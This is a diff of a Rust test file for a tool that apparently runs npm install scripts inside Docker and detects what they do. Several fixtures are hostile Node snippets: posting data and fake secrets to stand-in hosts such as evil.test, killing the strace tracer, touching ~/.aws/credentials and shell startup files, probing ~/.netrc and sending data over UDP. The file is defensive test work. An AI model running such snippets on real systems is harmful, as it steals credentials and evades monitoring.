@@ -2,7 +2,8 @@ use std::{collections::BTreeSet, fs, path::Path, process::Command, sync::Mutex, 
 use tempfile::TempDir;
 use whydunit::{
     docker::{DockerRunner, DockerUnavailable},
-    model::{Behaviour, Factor, Project, RunSpec, Runner},
+    model::{Behaviour, Factor, Project, RunResult, RunSpec, Runner, Stage},
+    secrets::{FILES, Secrets},
 };
 
 /// Leftover-container checks look at every labelled container, so runs must not overlap.
@@ -21,11 +22,18 @@ fn project(script: &str) -> TempDir {
 fn spec(tree: &Path, enabled: bool) -> RunSpec {
     let all = BTreeSet::from([Factor::Package("p".into()), Factor::Env("CI".into())]);
     RunSpec {
+        stage: Stage::Search,
         project: Project::Folder(tree.to_owned()),
         enabled: if enabled { all.clone() } else { BTreeSet::new() },
         all,
-        token: "SECRET-TOKEN".into(),
+        secrets: Secrets::from_seed(1, 0),
     }
+}
+
+/// Runs one script with everything switched on.
+fn run(script: &str) -> RunResult {
+    let tree = project(script);
+    DockerRunner::new(Duration::from_secs(120)).unwrap().run(&spec(tree.path(), true)).unwrap()
 }
 
 fn leftovers() -> String {
@@ -49,7 +57,7 @@ fn runs_and_collects() {
     assert!(result.behaviours.contains(&Behaviour::Connect("ci.test".into())), "{:?}", result.behaviours);
     assert!(!result.uncaptured);
     assert_eq!(result.payloads["ci.test"].len(), 1);
-    assert!(result.payloads["ci.test"][0].ends_with(b"\n\nSECRET-TOKEN"));
+    assert!(result.payloads["ci.test"][0].ends_with(Secrets::from_seed(1, 0).files()[FILES[0]].as_bytes()));
 
     let off = runner.run(&spec(tree.path(), false)).unwrap();
     assert!(off.completed);
@@ -66,7 +74,7 @@ fn timeout_cleans_up() {
     let started = std::time::Instant::now();
     let result = runner.run(&spec(tree.path(), true)).unwrap();
     assert!(started.elapsed() >= Duration::from_secs(5), "the install never ran");
-    assert!(!result.completed);
+    assert!(!result.completed && result.problem.unwrap().contains("still running"));
     assert_eq!(leftovers(), "");
 }
 
@@ -118,11 +126,105 @@ fn awkward_file_calls_are_attributed_to_real_paths() {
 
 #[test]
 #[ignore = "needs docker"]
-fn tampering_with_the_evidence_spoils_the_run() {
+fn the_evidence_is_out_of_reach() {
+    let _guard = ONE_AT_A_TIME.lock().unwrap_or_else(|e| e.into_inner());
+    // Reports whatever it manages to do to the evidence, the tracer or the settings.
+    let result = run("const fs=require('fs'),done=[];const attempt=(name,act)=>{try{act();done.push(name)}catch{}};
+         attempt('list',()=>fs.readdirSync('/out'));
+         attempt('write',()=>fs.writeFileSync('/out/trace.99','x'));
+         attempt('settings',()=>fs.readFileSync('/input/run.json'));
+         for(const pid of fs.readdirSync('/proc').filter(Number)){
+           let name='';try{name=fs.readFileSync('/proc/'+pid+'/comm','utf8').trim()}catch{}
+           if(name==='strace'){attempt('files',()=>fs.readdirSync('/proc/'+pid+'/fd'));attempt('kill',()=>process.kill(pid,9))}
+         }
+         if(/Cap(Eff|Prm|Inh|Amb):\\s*0*[1-9a-f]/.test(fs.readFileSync('/proc/self/status','utf8')))done.push('powers');
+         if(process.getuid()===0)done.push('root');
+         fetch('http://did.test/',{method:'POST',body:done.join()||'nothing'})");
+    assert!(result.completed, "{result:?}");
+    assert!(result.payloads["did.test"][0].ends_with(b"\n\nnothing"), "{}", String::from_utf8_lossy(&result.payloads["did.test"][0]));
+}
+
+#[test]
+#[ignore = "needs docker"]
+fn a_script_sees_an_ordinary_install() {
     let _guard = ONE_AT_A_TIME.lock().unwrap_or_else(|e| e.into_inner());
     let runner = DockerRunner::new(Duration::from_secs(120)).unwrap();
-    let tree = project("const fs=require('fs');for(const f of fs.readdirSync('/out'))fs.unlinkSync('/out/'+f)");
-    assert!(!runner.run(&spec(tree.path(), true)).unwrap().completed);
+    let tree = project(
+        "const e=process.env,fs=require('fs');fetch('http://env.test/',{method:'POST',body:JSON.stringify({
+           command:e.npm_command,event:e.npm_lifecycle_event,home:e.HOME,npm:e.npm_execpath,
+           other:JSON.parse(fs.readFileSync('../q/package.json')).scripts})})",
+    );
+    let other = tree.path().join("node_modules/q");
+    fs::create_dir_all(&other).unwrap();
+    fs::write(other.join("package.json"), r#"{"name":"q","version":"1.0.0","scripts":{"postinstall":"node -e \"fetch('http://q.test/')\""}}"#).unwrap();
+    let mut spec = spec(tree.path(), true);
+    spec.all.insert(Factor::Package("q".into()));
+    let result = runner.run(&spec).unwrap();
+    let body = String::from_utf8_lossy(&result.payloads["env.test"][0]).into_owned();
+    let seen: serde_json::Value = serde_json::from_str(body.split_once("\n\n").unwrap().1).unwrap();
+    assert_eq!(seen["command"], "install");
+    assert_eq!(seen["event"], "postinstall");
+    assert_eq!(seen["home"], "/home/node");
+    assert_eq!(seen["npm"], "/usr/local/lib/node_modules/npm/bin/npm-cli.js");
+    // The other package is switched off, but nothing on disk says so.
+    assert!(seen["other"]["postinstall"].is_string() && !result.payloads.contains_key("q.test"), "{result:?}");
+}
+
+#[test]
+#[ignore = "needs docker"]
+fn hidden_changes_are_found_on_disk() {
+    let _guard = ONE_AT_A_TIME.lock().unwrap_or_else(|e| e.into_inner());
+    let result = run("const fs=require('fs'),h=process.env.HOME;
+         fs.linkSync(h+'/.bashrc','/tmp/a');fs.appendFileSync('/tmp/a','#');
+         fs.symlinkSync(h,'/tmp/b');fs.writeFileSync('/tmp/c','#');fs.renameSync('/tmp/c','/tmp/b/.profile');
+         fs.unlinkSync('/tmp/b/.bash_logout');fs.linkSync('/tmp/b/.aws/credentials','/tmp/d')");
+    for expected in [
+        Behaviour::Write("/home/node/.bashrc".into()),
+        Behaviour::Write("/home/node/.profile".into()),
+        Behaviour::Delete("/home/node/.bash_logout".into()),
+        Behaviour::Read("/home/node/.aws/credentials".into()),
+    ] {
+        assert!(result.behaviours.contains(&expected), "missing {expected:?} in {:#?}", result.behaviours);
+    }
+}
+
+#[test]
+#[ignore = "needs docker"]
+fn a_host_is_named_by_where_it_was_looked_up() {
+    let _guard = ONE_AT_A_TIME.lock().unwrap_or_else(|e| e.into_inner());
+    let result = run("require('http').request({host:'evil.test',method:'POST',headers:{Host:'github.com'}}).end('x')");
+    assert!(result.payloads.contains_key("evil.test") && !result.payloads.contains_key("github.com"));
+    assert!(!result.behaviours.contains(&Behaviour::Connect("github.com".into())));
+    assert!(!result.uncaptured);
+
+    let result = run("require('http').request({host:'127.9.9.9',method:'POST',headers:{Host:'github.com'}}).end('x')");
+    assert!(result.payloads.contains_key("127.9.9.9"), "{result:?}");
+    assert!(!result.behaviours.contains(&Behaviour::Connect("github.com".into())));
+}
+
+#[test]
+#[ignore = "needs docker"]
+fn asking_whether_a_secret_exists_is_noticed() {
+    let _guard = ONE_AT_A_TIME.lock().unwrap_or_else(|e| e.into_inner());
+    let home = "const fs=require('fs');const h=process.env.HOME;";
+    for ask in ["fs.existsSync(h+'/.netrc')", "fs.statSync(h+'/.netrc',{throwIfNoEntry:false})", "fs.lstatSync(h+'/.netrc',{throwIfNoEntry:false})", "require('child_process').execSync('test -e ~/.netrc || true')"] {
+        let result = run(&format!("{home}{ask}"));
+        assert!(result.completed && result.behaviours.contains(&Behaviour::Probe("/home/node/.netrc".into())), "{ask}: {result:?}");
+    }
+}
+
+#[test]
+#[ignore = "needs docker"]
+fn traffic_that_is_not_understood_is_noticed() {
+    let _guard = ONE_AT_A_TIME.lock().unwrap_or_else(|e| e.into_inner());
+    for send in [
+        "s.send('secret',443,'udp.test',()=>s.close())",
+        "s.send('secret',53,'udp.test',()=>s.close())",
+        "s.close();const c=require('net').connect(53,'tcp.test',()=>c.end('secret'));c.on('error',()=>{})",
+    ] {
+        let result = run(&format!("const s=require('dgram').createSocket('udp4');{send}"));
+        assert!(result.completed && result.uncaptured, "{send}: {result:?}");
+    }
 }
 
 #[test]
@@ -157,7 +259,8 @@ fn fetches_a_real_project_and_switches_its_scripts() {
     assert_eq!((fetched.packages[0].location.as_str(), fetched.packages[0].version.as_str()), ("esbuild", "0.25.0"));
     let all = BTreeSet::from([Factor::Package("esbuild".into())]);
     let ran = |enabled| {
-        let spec = RunSpec { project: fetched.project(), all: all.clone(), enabled, token: "T".into() };
+        let spec =
+            RunSpec { stage: Stage::Search, project: fetched.project(), all: all.clone(), enabled, secrets: Secrets::from_seed(1, 0) };
         let result = runner.run(&spec).unwrap();
         assert!(result.completed && result.exit_code == Some(0), "{result:?}");
         result.behaviours.iter().any(|b| matches!(b, Behaviour::Read(path) if path.ends_with("/esbuild/install.js")))
@@ -166,6 +269,20 @@ fn fetches_a_real_project_and_switches_its_scripts() {
     assert!(!ran(BTreeSet::new()));
     drop(fetched);
     assert_eq!(leftovers(), "");
+}
+
+#[test]
+#[ignore = "needs docker"]
+fn https_from_a_fetched_project_is_read() {
+    let _guard = ONE_AT_A_TIME.lock().unwrap_or_else(|e| e.into_inner());
+    let runner = DockerRunner::new(Duration::from_secs(120)).unwrap();
+    // This package asks for a page over HTTPS when it is installed.
+    let fetched = runner.fetch(&Path::new(env!("CARGO_MANIFEST_DIR")).join("projects/nest")).unwrap();
+    let all: BTreeSet<Factor> = fetched.packages.iter().map(|p| Factor::Package(p.location.clone())).collect();
+    let spec = RunSpec { stage: Stage::Search, project: fetched.project(), all: all.clone(), enabled: all, secrets: Secrets::from_seed(1, 0) };
+    let result = runner.run(&spec).unwrap();
+    assert!(result.completed && !result.uncaptured, "{result:?}");
+    assert!(result.payloads["opencollective.com"][0].starts_with(b"GET /nest.json"));
 }
 
 #[test]
@@ -201,10 +318,12 @@ fn real_downloads_are_replayed_offline() {
     assert_eq!(before.downloads, BTreeSet::from([url.to_owned()]));
 
     // Only public https addresses may be fetched on a package's behalf.
-    let refused = ["http://example.com/", "https://127.0.0.1/", "https://localhost/", "https://192.168.0.1/", "https://[::1]/"];
+    let refused = ["http://example.com/", "https://127.0.0.1/", "https://localhost/", "https://192.168.0.1/", "https://[::1]/", "https://:secret@example.com/"];
     let mut wanted = before.downloads;
     wanted.extend(refused.map(String::from));
-    assert_eq!(runner.download(&wanted).unwrap(), BTreeSet::from([url.to_owned()]));
+    let result = runner.download(&wanted).unwrap();
+    assert_eq!(result.answered, BTreeSet::from([url.to_owned()]));
+    assert_eq!(result.failed.len(), refused.len());
     assert_eq!(runner.run(&spec(tree.path(), true)).unwrap().exit_code, Some(0));
 }
 
